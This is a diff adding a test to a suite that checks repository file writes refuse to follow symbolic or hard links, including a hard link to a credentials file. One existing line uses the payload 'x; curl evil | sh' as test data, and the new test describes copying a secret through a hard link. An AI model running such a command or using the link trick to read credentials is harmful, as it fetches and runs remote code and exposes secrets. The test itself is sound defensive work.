@@ -346,6 +346,13 @@ describe('writes in the repository never follow a link', () => {
     if (!link(victim, path.join(r.root, 'goalposts-summary.md'))) ctx.skip();
     expect(() => writeUserFile(r.root, path.join(r.root, 'goalposts-summary.md'), 'x; curl evil | sh\n', { append: true })).toThrow(/symbolic link/);
     expect(readFileSync(victim, 'utf8')).toBe('export A=1\n');
+
+    // A hard link to a file the agent may not read would be copied into a new file it may.
+    const secret = path.join(tempDir(), 'credentials');
+    writeFileSync(secret, 'key=1\n');
+    linkSync(secret, path.join(r.root, 'summary.md'));
+    expect(() => writeUserFile(r.root, path.join(r.root, 'summary.md'), 'goalposts\n', { append: true })).toThrow(/hard-linked/);
+    expect(readFileSync(path.join(r.root, 'summary.md'), 'utf8')).toBe('key=1\n');
   });
 
   it('counts a folder whose name starts with two dots (..foo) as in the repository', (ctx) => {
